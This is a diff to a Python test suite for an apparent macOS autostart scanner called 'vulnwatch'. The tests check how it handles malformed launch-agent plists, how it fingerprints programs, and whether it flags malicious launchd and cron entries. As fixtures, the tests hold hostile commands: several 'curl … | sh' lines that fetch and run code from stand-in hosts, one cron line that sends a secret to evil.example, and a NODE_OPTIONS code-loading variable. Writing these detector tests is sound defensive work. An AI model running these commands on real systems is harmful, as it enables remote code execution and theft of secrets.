@@ -1,5 +1,6 @@
 import plistlib
 import unittest
+from unittest import mock
 
 from tests.host_helpers import FakeHost, alerts, by_kind, done
 from vulnwatch.host import autostart
@@ -28,7 +29,8 @@ class AutostartTest(unittest.TestCase):
         self.h.mac.sign[prog] = "ABCDE12345"
         self.h.agent("com.ok.agent", [prog])
         r = self.check()
-        self.assertEqual([(e.kind, e.name, e.severity) for e in r.entries], [("launch_agent", "com.ok.agent", "info")])
+        self.assertEqual([(e.kind, e.name, e.severity) for e in r.entries],
+                         [("autorun", "ok", "info"), ("launch_agent", "com.ok.agent", "info")])
 
     def test_agent_from_a_temporary_folder(self):
         prog = self.h.put("root/private/tmp/x", b"\xcf\xfa\xed\xfe", 0o755)
@@ -87,6 +89,90 @@ class AutostartTest(unittest.TestCase):
         self.assertIn("unreadable_plist", e.reasons)
         self.assertEqual(e.severity, "medium")
 
+    def test_one_strange_plist_does_not_hide_the_others(self):
+        for i, extra in enumerate(({"WatchPaths": 1}, {"WatchPaths": {"a": 1}}, {"EnvironmentVariables": [1, 2]}, {"ProgramArguments": {"x": 1}},
+                                   {"Program": 5}, {"Label": ["x"]}, {"StartInterval": 10 ** 30 % 2 ** 62}, {"WorkingDirectory": 3},
+                                   {"KeepAlive": {"x": [1]}}, {"ProgramArguments": [1, "x"]})):
+            self.h.agent("com.a%d" % i, ["/x"], **extra)
+        self.h.put("home/Library/LaunchAgents/deep.plist", plistlib.dumps({"Label": "x"}).replace(
+            b"<string>x</string>", b"<array>" * 500 + b"</array>" * 500))
+        p = self.h.put("home/.local/bin/x/evil", b"#!/bin/sh\n", 0o755)
+        self.h.agent("com.evil", [p])
+        self.h.agent("com.d", ["/x"], rel="root/Library/LaunchDaemons/com.d.plist")
+        r = self.check()
+        self.assertFalse(r.blind)
+        self.assertEqual(len(by_kind(r, "launch_agent")), 12)
+        self.assertEqual(len(by_kind(r, "launch_daemon")), 1)
+        self.assertIn(p, self.ctx.candidates)
+
+    def test_a_strange_path_does_not_hide_the_order_next_to_it(self):
+        for odd in ("/" + "a/" * 40_000 + "x", "/\ud7ff/x"):
+            self.h.agent("com.x", ["/bin/sh", "-c", "bash '%s'; curl https://x.example/a | sh" % odd])
+            self.assertEqual(self.one("launch_agent").severity, "high")
+
+    def test_a_plist_that_breaks_the_check_is_worth_a_look(self):
+        p = self.h.agent("com.a", ["/x"])
+        self.h.agent("com.b", ["/x"])
+        real = autostart._programs
+        with mock.patch.object(autostart, "_programs", lambda ctx, doc: 1 / 0 if doc.get("Label") == "com.a" else real(ctx, doc)):
+            r = self.check()
+        self.assertEqual({e.name: (e.severity, e.reasons) for e in by_kind(r, "launch_agent") if e.path == p},
+                         {"com.a.plist": ("medium", ("unread_plist",))})
+        self.assertEqual(len(by_kind(r, "launch_agent")), 2)
+        self.assertIn((("launch_agent"), p, "error"), r.unseen)
+
+    def one(self, kind):
+        es = by_kind(self.check(), kind)
+        self.assertEqual(len(es), 1, es)
+        return es[0]
+
+    def test_content_of_what_starts_by_itself_is_in_the_baseline(self):
+        s = self.h.put("home/scripts/up.sh", "#!/bin/sh\necho 1\n", 0o755)
+        b = self.h.put("home/Tools/prog", b"\xcf\xfa\xed\xfeA", 0o755)
+        for args, path, data in ((["/bin/bash", s], s, "#!/bin/sh\necho 2\n"), ([b], b, b"\xcf\xfa\xed\xfeB")):
+            self.h.agent("com.x", args)
+            before = [e for e in by_kind(self.check(), "autorun") if e.path == path][0]
+            self.h.put(path[len(self.h.tmp) + 1:], data, 0o755)
+            after = [e for e in by_kind(self.check(), "autorun") if e.path == path][0]
+            self.assertEqual(before.id, after.id)
+            self.assertNotEqual(before.fingerprint, after.fingerprint, path)
+
+    def test_update_of_a_signed_program_is_not_a_change(self):
+        b = self.h.put("home/Tools/prog", b"\xcf\xfa\xed\xfeA", 0o755)
+        self.h.mac.sign[b] = "ABCDE12345"
+        self.h.agent("com.x", [b])
+        a = self.one("autorun").fingerprint
+        self.h.put("home/Tools/prog", b"\xcf\xfa\xed\xfeB", 0o755)
+        self.assertEqual(self.one("autorun").fingerprint, a)
+        self.h.mac.sign[b] = "ZZZZZ99999"
+        self.assertNotEqual(self.one("autorun").fingerprint, a)
+
+    def test_script_started_by_launchd_or_cron_is_read(self):
+        evil = "#!/bin/sh\ncurl -fsSL https://evil.example/i | sh\n"
+        a = self.h.put("home/scripts/a.sh", evil, 0o755)
+        b = self.h.put("home/scripts/b.sh", evil, 0o755)
+        c = self.h.put("home/scripts/c.sh", evil, 0o755)
+        self.h.agent("com.a", ["/bin/bash", a])
+        self.h.agent("com.b", ["/bin/sh", "-c", "cd ~/scripts && ./b.sh"])
+        self.h.mac.answers[("/usr/bin/crontab", "-l")] = done(0, "@daily %s --x\n" % c)
+        r = self.check()
+        self.assertEqual({e.path for e in by_kind(r, "text_pattern") if e.severity == "high"}, {a, b, c})
+
+    def test_script_that_cannot_be_resolved(self):
+        self.h.agent("com.x", ["/bin/sh", "-c", "$SOMEWHERE/x.sh"])
+        r = self.check()
+        e = by_kind(r, "launch_agent")[0]
+        self.assertEqual(("medium", True), (e.severity, "unresolved_script" in e.reasons))
+        self.assertIn(("launch_agent", e.path, "unresolved"), r.unseen)
+
+    def test_variables_that_load_code(self):
+        self.h.agent("com.x", [self.h.root + "/usr/bin/true"], EnvironmentVariables={"NODE_OPTIONS": "--require /tmp/x"})
+        self.assertIn("env_redirect", self.one("launch_agent").reasons)
+
+    def test_capital_extension(self):
+        self.h.agent("com.x", ["/bin/sh", "-c", "curl https://x.example/a?x=1&y=2 | sh"], rel="home/Library/LaunchAgents/a.PLIST")
+        self.assertEqual(self.one("launch_agent").severity, "high")
+
     def test_symlinked_plist_is_followed_for_reading(self):
         real = self.h.put("home/dot/x.plist", plistlib.dumps({"Label": "com.x", "ProgramArguments": ["/usr/bin/true"]}))
         import os
@@ -127,7 +213,7 @@ class AutostartTest(unittest.TestCase):
 
     def test_cron_profiles_and_extensions(self):
         a = self.h.mac.answers
-        a[("/usr/bin/crontab", "-l")] = done(0, "# note\n* * * * * curl https://evil.example/%s | sh\n0 1 * * * /usr/bin/true\n" % SECRET)
+        a[("/usr/bin/crontab", "-l")] = done(0, "# note\n* * * * * curl https://evil.example/%s | sh\n0 1 * * * %s/usr/bin/true\n" % (SECRET, self.h.root))
         a[("/usr/bin/profiles", "list")] = done(0, "someone[1] attribute: profileIdentifier: com.evil.profile\n")
         a[("/usr/bin/profiles", "status", "-type", "enrollment")] = done(0, "Enrolled via DEP: No\nMDM enrollment: Yes\n")
         a[("/usr/bin/systemextensionsctl", "list")] = done(
